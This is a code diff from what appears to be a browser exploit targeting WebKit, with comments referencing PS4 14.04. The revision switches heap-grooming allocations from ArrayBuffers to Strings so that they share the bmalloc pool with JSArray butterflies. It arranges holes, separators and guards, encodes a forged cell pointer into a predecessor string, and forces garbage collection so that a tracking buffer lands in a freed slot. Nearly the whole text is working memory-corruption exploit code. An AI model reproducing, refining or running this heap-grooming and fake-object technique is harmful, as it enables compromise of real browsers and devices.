@@ -157,7 +157,7 @@ const COMPOSE_DELAY_MS = _g("comp", 100);
 
 const CORE_MEM_WITHOUT_CARRIER =
   DRAIN_COUNT * DRAIN_SIZE +
-  SLAB_SIZE +
+  // SLAB_SIZE removed: run42 uses String holes (can't transfer via MessageChannel, freed via GC)
   BUTTERFLY_HOLE_SIZE * 2 +
   SEPARATOR_SIZE * 2 +
   EARLY_HOLE_SIZE +
@@ -258,6 +258,7 @@ let hostAddress = NaN;
 let fakeAddress = NaN;
 
 let predecessorWords = null;
+let predecessorStr = null;
 let pointerLow = 0;
 let pointerHigh = 0;
 let targetAddress = NaN;
@@ -341,7 +342,9 @@ function hex(value) {
 }
 
 function buffer(size) {
-  return new ArrayBuffer(size);
+  // run42: String backing (WTF::StringImpl) lives in fastMalloc / bmalloc large-object pool,
+  // same as JSArray butterfly. ArrayBuffer backing lives in Gigacage (separate cage) — wrong pool.
+  return 'x'.repeat(size >> 1);
 }
 
 function allZero(bytes, start, end) {
@@ -530,6 +533,7 @@ function releaseAttemptAllocations() {
   capturedString = null;
   capturedWords = null;
   predecessorWords = null;
+  predecessorStr = null;
   keepAlive = null;
   try {
     history.replaceState(null, "");
@@ -639,6 +643,7 @@ function resetAttemptState() {
   hostAddress = NaN;
   fakeAddress = NaN;
   predecessorWords = null;
+  predecessorStr = null;
   keepAlive = new Array(DRAIN_COUNT + 3);
   keepIndex = 0;
   pointerLow = 0;
@@ -897,8 +902,34 @@ function fillRawCellPointers(backing, pointer) {
     throw new Error("pointer-fill-verification-failed");
 }
 
+// run42: build predecessor as an immutable String of PREDECESSOR_SIZE bytes.
+// Each 8-byte qword = [low16, hi16, phigh16, 0] encoding the full 48-bit fakeAddress.
+// UTF-16 LE: 4 chars × 2 bytes = 8 bytes per qword.
+function buildPredecessorString(pointer) {
+  const ph = Math.floor(pointer / 0x100000000);
+  const pl = pointer - ph * 0x100000000;
+  if (
+    !plausibleCell(pointer) ||
+    ph < 0 || ph > 0xffff ||
+    Math.floor(pl) !== pl ||
+    pl < 0 || pl > 0xffffffff ||
+    pl + ph * 0x100000000 !== pointer
+  )
+    throw new Error("invalid-low48-fake-address");
+  pointerLow = pl;
+  pointerHigh = ph;
+  const unit = String.fromCharCode(pl & 0xffff, (pl >> 16) & 0xffff, ph & 0xffff, 0);
+  predecessorStr = unit.repeat(PREDECESSOR_SIZE >> 3);
+  if (predecessorStr.length !== PREDECESSOR_SIZE >> 1)
+    throw new Error("pointer-fill-verification-failed");
+  predecessorWords = { length: PREDECESSOR_SIZE >> 2 };
+  return predecessorStr;
+}
+
 function clearPredecessor() {
-  if (predecessorWords !== null) predecessorWords.fill(0);
+  // run42: String predecessor is immutable; null refs so GC can collect.
+  predecessorStr = null;
+  predecessorWords = null;
 }
 
 function loadHistoryCritical() {
@@ -1225,34 +1256,36 @@ function loadHistoryCritical() {
 function runGroomAndLoad() {
   try {
     emit("SSV-GROOM-ENTER", `n=${DRAIN_COUNT}`);
-    // Post to OPEN port first, then close to flush the queue and free the backing
-    // store. Pre-closing before postMessage silently drops the transfer on PS4
-    // 14.04 WebKit — the slab/holes are never freed so the butterfly has no hole.
-    const channel = new MessageChannel();
+
+    // run42: String holes (WTF::StringImpl → fastMalloc / bmalloc large-object pool).
+    // ArrayBuffer holes lived in Gigacage (separate virtual cage from fastMalloc).
+    // JSArray butterfly lives in bmalloc large-object pool — same as WTF::StringImpl.
+    // Strings cannot be transferred via MessageChannel, so holes are freed by:
+    //   1. Dropping refs (holes[] cleared) inside port2.onmessage
+    //   2. Allocating pressure objects to push GC heap past threshold → full collection
+    //   3. loadHistoryCritical runs after, tracking buffer lands in freed finalHole space.
 
     for (let i = 0; i < DRAIN_COUNT; ++i)
       keepAlive[keepIndex++] = buffer(DRAIN_SIZE);
 
-    let slab = buffer(SLAB_SIZE);
-    channel.port1.postMessage(0, [slab]); // transfer to open port
-    slab = null;
-    channel.port1.close(); // closing port2 flushes its queue → slab freed
-    channel.port2.close();
+    // Allocate holes in sequential order: they pack contiguously in bmalloc.
+    const holes = [
+      buffer(BUTTERFLY_HOLE_SIZE), // [0] bfly1
+      buffer(SEPARATOR_SIZE),       // [1] sep2  — kept alive (blocks coalescing)
+      buffer(BUTTERFLY_HOLE_SIZE), // [2] bfly2
+      buffer(SEPARATOR_SIZE),       // [3] sep   — kept alive
+      buffer(EARLY_HOLE_SIZE),     // [4] earlyHole
+      buffer(GUARD_SIZE),          // [5] guard  — kept alive
+    ];
+    // Predecessor allocated at position 7, contiguous with finalHole at position 8.
+    // buildPredecessorString encodes fakeAddress as UTF-16 qwords in the String backing.
+    const predecessor = buildPredecessorString(fakeAddress);
+    holes.push(buffer(FINAL_HOLE_SIZE)); // [6] finalHole — freed, tracking buf lands here
 
-    const butterflyHole1 = buffer(BUTTERFLY_HOLE_SIZE);
-    const separator2 = buffer(SEPARATOR_SIZE); // block bfly1+bfly2 coalescing
-    const butterflyHole2 = buffer(BUTTERFLY_HOLE_SIZE);
-    const separator = buffer(SEPARATOR_SIZE);
-    const earlyHole = buffer(EARLY_HOLE_SIZE);
-    const guard = buffer(GUARD_SIZE);
-    const predecessor = buffer(PREDECESSOR_SIZE);
-    const finalHole = buffer(FINAL_HOLE_SIZE);
-
-    fillRawCellPointers(predecessor, fakeAddress);
-    keepAlive[keepIndex++] = separator2;
-    keepAlive[keepIndex++] = separator;
-    keepAlive[keepIndex++] = guard;
-    keepAlive[keepIndex++] = predecessor;
+    keepAlive[keepIndex++] = holes[1]; // separator2
+    keepAlive[keepIndex++] = holes[3]; // separator
+    keepAlive[keepIndex++] = holes[5]; // guard
+    keepAlive[keepIndex++] = predecessorStr; // predecessor (kept alive)
     emit(
       "PREDECESSOR-FILLED",
       `qwords=${PREDECESSOR_SIZE / 8}` + `-fake=${hex(fakeAddress)}`,
@@ -1260,43 +1293,30 @@ function runGroomAndLoad() {
 
     criticalBarrier(fakeAddress, targetAddress);
 
-    // run41: async hole-free — loadHistoryCritical runs in port2.onmessage so the
-    // butterfly allocates AFTER MessageChannel delivery (after transferred backing
-    // stores are freed in the receiver context). Fixes the sync-timing issue where
-    // close() was called before the event loop could free the holes.
     const channel2 = new MessageChannel();
-    const _gcAvail = typeof window.gc === "function";
     channel2.port2.onmessage = function () {
       try {
-        if (_gcAvail) {
-          window.gc();
-        } else {
-          const _p = new Array(50000);
-          for (let _i = 0; _i < 50000; _i++) _p[_i] = { v: _i };
-          _p.length = 0;
-        }
-        loadHistoryCritical();
+        // Drop hole refs: holes[0,2,4,6] freed; [1,3,5] still alive via keepAlive.
+        holes.length = 0;
+        // Null large graph objects to maximise GC sweep size.
         outerGraph = null;
         fillerGraph = null;
-        try {
-          history.replaceState(null, "");
-        } catch (_) {}
+        // ~300K short-lived objects push GC heap past threshold → full collection,
+        // which frees the freed String backing stores in fastMalloc large-object pool.
+        const _p = new Array(300000);
+        for (let _i = 0; _i < 300000; _i++) _p[_i] = { v: _i, w: _i * 2 };
+        _p.length = 0;
+        loadHistoryCritical();
+        try { history.replaceState(null, ""); } catch (_) {}
       } catch (error) {
-        try {
-          clearPredecessor();
-        } catch {}
+        try { clearPredecessor(); } catch {}
         retrySafe = true;
         compositionError = error;
         compositionState = -1;
       }
       reportComposition();
     };
-    channel2.port1.postMessage(0, [
-      butterflyHole1,
-      butterflyHole2,
-      earlyHole,
-      finalHole,
-    ]);
+    channel2.port1.postMessage(0); // no transferables — just trigger async delivery
     channel2.port1.close();
     keepAlive[keepIndex++] = channel2;
     return; // reportComposition() deferred to onmessage
